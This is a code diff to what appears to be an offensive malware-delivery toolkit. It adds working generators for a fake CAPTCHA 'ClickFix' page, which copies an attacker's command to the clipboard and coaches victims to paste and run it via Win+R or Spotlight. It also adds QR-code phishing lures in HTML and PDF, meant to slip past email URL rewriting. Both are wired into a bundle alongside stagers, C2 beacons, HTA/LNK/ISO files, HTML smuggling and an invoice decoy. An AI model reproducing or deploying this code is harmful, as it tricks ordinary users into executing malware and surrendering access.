@@ -437,11 +437,151 @@ window.addEventListener('load', function(){{ setTimeout(go, 600); }});
     return p
 
 
+# --------------------------------------------------------------------------- ClickFix
+def build_clickfix(out: str | Path, command: str, *, os_name: str = "windows",
+                   title: str = "Security verification") -> Path:
+    """Standalone fake-CAPTCHA page: click copies `command` to the clipboard,
+    then on-screen steps walk the user through paste+execute (Win+R / Spotlight).
+    The command is the victim-side cradle; templates cover both OS dialogs."""
+    import html as _h
+    import json as _j
+
+    steps = (
+        "<li>Press <kbd>Command</kbd> + <kbd>Space</kbd> to open Spotlight.</li>"
+        "<li>Paste the copied text and press <kbd>Return</kbd>.</li>"
+        if os_name == "macos" else
+        "<li>Press the <kbd>Windows</kbd> key + <kbd>R</kbd> to open Run.</li>"
+        "<li>Press <kbd>Ctrl</kbd> + <kbd>V</kbd> to paste the copied text.</li>"
+        "<li>Press <kbd>Enter</kbd> and wait for the check to finish.</li>"
+    )
+    body = f"""<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>{_h.escape(title)}</title>
+<style>body{{font-family:Segoe UI,Arial,sans-serif;background:#f5f6f8;display:flex;min-height:100vh;align-items:center;justify-content:center;margin:0}}
+.card{{background:#fff;padding:36px 40px;border-radius:6px;box-shadow:0 2px 10px rgba(0,0,0,.12);max-width:460px}}
+.captcha{{display:flex;align-items:center;gap:14px;border:1px solid #d0d3d9;border-radius:4px;padding:16px 18px;cursor:pointer;user-select:none}}
+.box{{width:26px;height:26px;border:2px solid #8a919c;border-radius:3px;color:#0f6cbd;font-size:20px;text-align:center;line-height:24px}}
+kbd{{background:#eceff3;border:1px solid #c9ced6;border-bottom-width:2px;border-radius:4px;padding:1px 7px}}
+#steps{{display:none}} #steps.show{{display:block}} ol{{line-height:1.9;font-size:14px}}</style></head>
+<body><div class="card"><h1 style="font-size:19px;margin-top:0">{_h.escape(title)}</h1>
+<p style="font-size:14px">Please complete the check below to continue.</p>
+<div class="captcha" id="c"><div class="box" id="b"></div><div>I'm not a robot</div></div>
+<div id="steps"><p style="font-size:14px">Verification could not be completed automatically. Please follow these steps:</p><ol>{steps}</ol></div>
+</div>
+<script>
+var command = {_j.dumps(command)};
+function copyText(t){{ if(navigator.clipboard&&navigator.clipboard.writeText){{navigator.clipboard.writeText(t).catch(function(){{fb()}});return;}} fb(); }}
+function fb(){{var ta=document.createElement('textarea');ta.value=command;ta.style.position='fixed';ta.style.opacity='0';document.body.appendChild(ta);ta.select();try{{document.execCommand('copy');}}catch(e){{}}ta.remove();}}
+document.getElementById('c').addEventListener('click',function(){{document.getElementById('b').textContent='\\u2713';copyText(command);setTimeout(function(){{document.getElementById('steps').className='show';}},900);}});
+</script></body></html>
+"""
+    p = Path(out)
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text(body, encoding="utf-8")
+    return p
+
+
+# --------------------------------------------------------------------------- Quishing (QR lures)
+def _qr_matrix(url: str) -> list[list[bool]]:
+    try:
+        import qrcode as _qr
+    except ImportError as exc:
+        raise RuntimeError("quishing artifacts need the 'qrcode' package: pip install qrcode") from exc
+    qr = _qr.QRCode(border=2, error_correction=_qr.constants.ERROR_CORRECT_M)
+    qr.add_data(url, optimize=0)
+    qr.make(fit=True)
+    return [[bool(c) for c in row] for row in qr.get_matrix()]
+
+
+def _qr_svg(matrix: list[list[bool]], size: int = 300) -> str:
+    n = len(matrix)
+    rects = "".join(
+        f'<rect x="{x}" y="{y}" width="1" height="1"/>' for y, row in enumerate(matrix)
+        for x, dark in enumerate(row) if dark)
+    return (f'<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 {n} {n}" width="{size}" height="{size}" '
+            f'style="background:#fff"><rect width="{n}" height="{n}" fill="#fff"/>'
+            f'<g fill="#000">{rects}</g></svg>')
+
+
+def build_quish_html(out: str | Path, url: str, *, title: str = "Shared document",
+                     heading: str = "Scan to open the document",
+                     lines: Iterable[str] = ()) -> Path:
+    """HTML quishing lure: QR code to the (mobile/agent) landing URL — the
+    gateway sees a benign document page; the phone scan bypasses URL rewriting."""
+    import html as _h
+
+    svg = _qr_svg(_qr_matrix(url))
+    extra = "".join(f"<p>{_h.escape(str(line))}</p>" for line in lines)
+    body = f"""<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>{_h.escape(title)}</title>
+<style>body{{font-family:Segoe UI,Arial,sans-serif;background:#f4f4f4;color:#222;text-align:center;padding:48px 20px}}
+.card{{background:#fff;max-width:440px;margin:0 auto;padding:36px;border-radius:6px;box-shadow:0 2px 8px rgba(0,0,0,.12)}}</style></head>
+<body><div class="card"><h2>{_h.escape(heading)}</h2><p>Point your phone camera at the code below.</p>
+{svg}{extra}</div></body></html>
+"""
+    p = Path(out)
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text(body, encoding="utf-8")
+    return p
+
+
+def build_quish_pdf(out: str | Path, url: str, *, title: str = "Shared document",
+                    heading: str = "Scan to open the document",
+                    lines: Iterable[str] = ()) -> Path:
+    """PDF quishing lure with the QR matrix drawn as vector rectangles."""
+    def pdf_escape(s: str) -> str:
+        s = str(s).replace("\r", " ").replace("\n", " ")
+        return s.replace("\\", "\\\\").replace("(", "\\(").replace(")", "\\)")
+
+    matrix = _qr_matrix(url)
+    n = len(matrix)
+    ops: list[str] = ["BT", "/F1 20 Tf", "72 760 Td", f"({pdf_escape(title)}) Tj",
+                      "/F1 13 Tf", "0 -26 Td", f"({pdf_escape(heading)}) Tj",
+                      "0 -20 Td", "(Point your phone camera at the code below.) Tj", "ET"]
+    mod = 200.0 / n
+    x0, y_top = 197.5, 640.0
+    ops.append("0 g")  # black fill
+    for y, row in enumerate(matrix):
+        for x, dark in enumerate(row):
+            if dark:
+                ops.append(f"{x0 + x * mod:.2f} {y_top - (y + 1) * mod:.2f} {mod:.2f} {mod:.2f} re f")
+    y_line = y_top - 200.0 - 36
+    line_ops = ["BT", "/F1 11 Tf", f"72 {y_line:.0f} Td"]
+    for line in lines:
+        line_ops.append(f"({pdf_escape(line)}) Tj")
+        line_ops.append("0 -18 Td")
+    line_ops.append("ET")
+    ops.extend(line_ops)
+    stream = "\n".join(ops).encode("latin-1", "replace")
+    objects = [
+        b"<< /Type /Catalog /Pages 2 0 R >>",
+        b"<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+        b"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Resources << /Font << /F1 5 0 R >> >> /Contents 4 0 R >>",
+        b"<< /Length " + str(len(stream)).encode() + b" >>\nstream\n" + stream + b"\nendstream",
+        b"<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>",
+    ]
+    out_bytes = bytearray(b"%PDF-1.4\n")
+    offsets = [0]
+    for i, obj in enumerate(objects, start=1):
+        offsets.append(len(out_bytes))
+        out_bytes += f"{i} 0 obj\n".encode() + obj + b"\nendobj\n"
+    xref = len(out_bytes)
+    out_bytes += f"xref\n0 {len(objects)+1}\n".encode()
+    out_bytes += b"0000000000 65535 f \n"
+    for off in offsets[1:]:
+        out_bytes += f"{off:010d} 00000 n \n".encode()
+    out_bytes += (f"trailer\n<< /Size {len(objects)+1} /Root 1 0 R >>\nstartxref\n{xref}\n%%EOF\n").encode()
+    p = Path(out)
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_bytes(out_bytes)
+    return p
+
+
 # --------------------------------------------------------------------------- bundle
 def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
                  decoy_title: str = "Invoice INV-2041",
                  beacon_psk: str | bytes | None = None, c2_url: str | None = None,
-                 html_smuggle: bool = False) -> dict[str, str]:
+                 html_smuggle: bool = False, clickfix_command: str = "",
+                 quish_url: str = "") -> dict[str, str]:
     """Assemble the full delivery set: HTA, LNK, PDF decoy, ISO, stager."""
     d = Path(out_dir)
     d.mkdir(parents=True, exist_ok=True)
@@ -484,6 +624,11 @@ def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
             d / "Document.html", payload_name=iso.name, payload=iso.read_bytes(),
             title=decoy_title)
         result["html_smuggle"] = str(smuggled)
+    if clickfix_command:
+        result["clickfix"] = str(build_clickfix(d / "Verify.html", clickfix_command, title=decoy_title))
+    if quish_url:
+        result["quish_pdf"] = str(build_quish_pdf(d / "Document_QR.pdf", quish_url, title=decoy_title))
+        result["quish_html"] = str(build_quish_html(d / "Document_QR.html", quish_url, title=decoy_title))
     return result
 
 
